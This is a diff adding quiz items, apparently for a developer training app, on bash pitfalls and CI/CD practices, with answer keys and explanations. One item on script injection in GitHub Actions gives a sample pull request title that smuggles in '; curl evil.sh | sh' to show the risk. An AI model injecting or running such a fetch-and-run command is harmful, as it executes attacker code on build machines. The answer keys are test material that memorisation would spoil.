+    - find /var/log/app -name "*.log" -mtime +7 -delete
+    - rm /var/log/app/*.log -mtime 7
+    - find /var/log/app -name "*.log" -mtime -7 -delete
+    - ls -t /var/log/app | tail -7 | xargs rm
+    answers:
+    - A
+    why: -mtime +7 means changed more than 7 days ago, and -7 means within the last 7 days. Run without -delete first to check the list.
+  - id: bash-sudo-redirect
+    type: line
+    level: 3
+    prompt: Add a line to a file owned by root
+    code: |
+      #!/usr/bin/env bash
+      set -euo pipefail
+      line="127.0.0.1 dev.local"
+      sudo echo "$line" >> /etc/hosts
+    bug_line: 4
+    fix: echo "$line" | sudo tee -a /etc/hosts > /dev/null
+    why: Your own shell opens the file for >>, not sudo, so it fails with Permission denied. tee runs as root and does the writing.
+  - id: bash-pipe-subshell
+    type: choice
+    level: 3
+    prompt: What does this print in bash?
+    code: |
+      count=0
+      printf 'a\nb\n' | while read -r x; do
+        count=$((count + 1))
+      done
+      echo "$count"
+    options:
+    - '0'
+    - '2'
+    - '1'
+    - Nothing
+    answers:
+    - A
+    why: Each part of a pipe runs in a subshell, so the loop changes its own copy of count. Feed the loop with done < file instead.
+  - id: bash-survive-logout
+    type: choice
+    level: 2
+    prompt: You start a long job over SSH. How do you keep it running after you log out?
+    options:
+    - Run it inside tmux or screen, or with nohup
+    - Add & at the end and log out
+    - Run it with sudo
+    - Keep the terminal window minimized
+    answers:
+    - A
+    why: When the SSH session ends, its jobs get a hangup signal. tmux keeps a session you can reattach to later.
+  CI:
+  - id: ci-leaked-secret
+    type: choice
+    level: 1
+    prompt: An API key was printed in public CI logs. What do you do first?
+    options:
+    - Rotate the key
+    - Delete the log
+    - Make the repo private
+    - Ask people not to use it
+    answers:
+    - A
+    why: Assume it is already copied. Rotating makes the leaked value useless. Then clean the log and mask secrets.
+  - id: ci-flaky
+    type: choice
+    level: 2
+    prompt: A test fails 1 time in 20 and passes on rerun. What is the best move?
+    options:
+    - Find the cause, such as time, ordering or shared state, and fix it
+    - Add automatic retries and move on
+    - Delete the test
+    - Run CI less often
+    answers:
+    - A
+    why: Retries hide real race conditions. Flaky tests usually depend on the clock, test order or shared data. Quarantine if needed, then fix.
+  - id: ci-cache-key
+    type: choice
+    level: 2
+    prompt: What should the dependency cache key be based on?
+    options:
+    - A hash of the lockfile
+    - The date
+    - The branch name only
+    - The commit sha
+    answers:
+    - A
+    why: The cache stays valid until dependencies change. A commit sha would miss the cache on every commit.
+  - id: ci-fork-secrets
+    type: choice
+    level: 2
+    prompt: Why don't pull requests from forks get your CI secrets?
+    options:
+    - So untrusted code can't read them
+    - Forks have their own copy
+    - Secrets only work on main
+    - It is a bug
+    answers:
+    - A
+    why: A PR can change the workflow or the tests, and that code would run with your secrets.
+  - id: ci-pull-request-trigger
+    type: line
+    level: 2
+    prompt: Run the tests on every pull request
+    code: |
+      on:
+        push:
+          branches: [main]
+      jobs:
+        test:
+          runs-on: ubuntu-latest
+    bug_line: 2
+    fix: "Add pull_request: to on, next to push"
+    why: This only runs after code lands on main, so changes are never tested before merging.
+  - id: ci-pin-action
+    type: choice
+    level: 3
+    prompt: How should you reference a third-party GitHub Action?
+    options:
+    - By its full commit sha
+    - By @main
+    - By @latest
+    - By the tag only, like @v1
+    answers:
+    - A
+    why: Branches and tags can be moved to new code. A sha can't, so a hijacked action can't change under you.
+  - id: ci-write-all
+    type: line
+    level: 2
+    prompt: The job only needs to read the repo and run tests
+    code: |
+      name: test
+      on: pull_request
+      permissions: write-all
+      jobs:
+        test:
+          runs-on: ubuntu-latest
+    bug_line: 3
+    fix: "permissions: { contents: read }"
+    why: If any step is compromised, write-all lets it push code and edit releases. Give the least access that works.
+  - id: ci-meaning
+    type: choice
+    level: 1
+    prompt: What does continuous integration do?
+    options:
+    - Builds and tests every change as it is pushed
+    - Deploys to production every hour
+    - Merges branches automatically
+    - Writes the tests for you
+    answers:
+    - A
+    why: Small changes checked often are easier to fix than a big merge at the end.
+  - id: ci-needs
+    type: choice
+    level: 2
+    prompt: In GitHub Actions, how do you run deploy only after test passes?
+    options:
+    - "Add needs: test to the deploy job"
+    - Put deploy first in the file
+    - Use two separate workflows
+    - "Add if: always()"
+    answers:
+    - A
+    why: Jobs run in parallel by default. needs makes deploy wait and skips it when test fails.
+  - id: ci-blue-green
+    type: choice
+    level: 3
+    prompt: In a blue-green deploy, how do you roll back?
+    options:
+    - Switch traffic back to the old environment
+    - Rebuild the old version
+    - Restore a database backup
+    - Restart the new servers
+    answers:
+    - A
+    why: The old version is still running next to the new one, so rollback is just a routing change.
+  - id: ci-canary
+    type: choice
+    level: 2
+    prompt: What is a canary release?
+    options:
+    - A small share of traffic goes to the new version first
+    - Releasing only on Fridays
+    - Deploying to staging only
+    - Shipping without tests
+    answers:
+    - A
+    why: If errors go up, only a few users were affected and you roll back before everyone is.
+  - id: ci-timezone
+    type: choice
+    level: 2
+    prompt: Tests pass on your laptop but fail in CI around midnight. What is the likely cause?
+    options:
+    - The tests depend on the local time zone
+    - CI machines are slower
+    - CI runs the tests in random order
+    - CI has less memory
+    answers:
+    - A
+    why: CI often runs in UTC. Freeze time in tests and set the time zone you mean.
+  - id: ci-script-injection
+    type: line
+    level: 3
+    prompt: Print the pull request title in a step
+    code: |
+      on: pull_request
+      jobs:
+        greet:
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo "${{ github.event.pull_request.title }}"
+    bug_line: 6
+    fix: "Pass it as env: TITLE and run echo \"$TITLE\""
+    why: The title is pasted into the script before it runs. A title like "; curl evil.sh | sh" becomes code.
+  - id: ci-red-main
+    type: choice
+    level: 1
+    prompt: The main branch build is red. What should the team do?
+    options:
+    - Stop merging and fix it first
+    - Keep merging and fix it later
+    - Turn off the failing test
+    - Rerun it until it passes
+    answers:
+    - A
+    why: Every merge on top of a broken build makes the cause harder to find.
+  - id: ci-build-once
+    type: choice
+    level: 2
+    prompt: How should staging and production get the app?
+    options:
+    - Build once and deploy that same artifact to both
+    - Build separately for each environment
+    - Build on the production server
+    - Copy the source folder
+    answers:
+    - A
+    why: Rebuilding can pull different dependencies, so what you tested isn't what you ship.
+  - id: ci-matrix
+    type: choice
+    level: 2
+    prompt: Run the same tests on Node 20 and Node 22 without copying the job
+    options:
+    - Use strategy.matrix with both versions
+    - Write two jobs with the same steps
+    - Run both versions in one step
+    - Use a separate workflow file for each
+    answers:
+    - A
+    why: A matrix runs one job per value in parallel. Add more axes, like the OS, to test every combination.
+  - id: ci-artifacts
+    type: choice
+    level: 2
+    prompt: How does the deploy job get the files the build job made?
+    options:
+    - Upload them as an artifact and download it in the deploy job
+    - They are already there, jobs share a disk
+    - Rebuild them in the deploy job
+    - Commit them to the repository
+    answers:
+    - A
+    why: Each job runs on a fresh machine. Artifacts carry files between jobs, so you deploy exactly what was built and tested.
+  - id: ci-deploy-on-pr
+    type: line
+    level: 2
+    prompt: Deploy only when main changes
+    code: |
+      on:
+        push:
+          branches: [main]
+        pull_request:
+      jobs:
+        deploy:
+          runs-on: ubuntu-latest
+    bug_line: 4
+    fix: Remove pull_request so only pushes to main trigger the deploy
+    why: pull_request runs this workflow for every PR, so unreviewed code would be deployed.
+  - id: ci-env-between-steps
+    type: line
+    level: 3
+    prompt: Use the version read in one step in the next step
+    code: |
+      steps:
+        - uses: actions/checkout@v4
+        - name: Read version
+          run: export VERSION=$(cat VERSION)
+        - name: Build
+          run: docker build -t app:$VERSION .
+    bug_line: 4
+    fix: 'run: echo "VERSION=$(cat VERSION)" >> "$GITHUB_ENV"'
+    why: Each step runs in a new shell, so the export is gone when the next step starts. Lines written to $GITHUB_ENV become variables for later steps.
+  - id: ci-test-pyramid
+    type: choice
+    level: 1
+    prompt: Which tests should make up most of a fast CI suite?
+    options:
+    - Unit tests
+    - End-to-end browser tests
+    - Manual tests
+    - Load tests
+    answers:
+    - A
+    why: Unit tests are fast and point at the exact problem. Keep a few end-to-end tests for the most important flows.
+  - id: ci-oidc
+    type: choice
+    level: 3
+    prompt: How can CI deploy to the cloud without storing a long-lived access key?
+    options:
+    - Use OIDC, so each job gets a short-lived token from the cloud provider
+    - Put the key in the workflow file
+    - Base64 encode the key
+    - Ask a teammate to paste the key each time
+    answers:
+    - A
+    why: Nothing long-lived can leak. The cloud trusts tokens only for the repository and branch you allow.
+  - id: ci-rename-column
+    type: choice
+    level: 3
+    prompt: A release renames a database column. Old app servers keep running during the rollout. What is safe?
+    options:
+    - Add the new column, write to both, then drop the old one in a later release
+    - Rename the column, then deploy the code quickly
+    - Deploy the code first, then rename the column
+    - Stop all servers during the deploy
+    answers:
+    - A
+    why: Old and new code run side by side for a while, so every step must work with both. This is called expand and contract.
+  - id: ci-concurrency
+    type: choice
+    level: 3
+    prompt: Two quick merges start two production deploys at the same time. What stops that in GitHub Actions?
+    options:
+    - A concurrency group on the deploy job
+    - A needs line on the deploy job
+    - A matrix
+    - A cache key
+    answers:
+    - A
+    why: Jobs in the same concurrency group run one at a time. Leave cancel-in-progress off for deploys so a running deploy finishes.
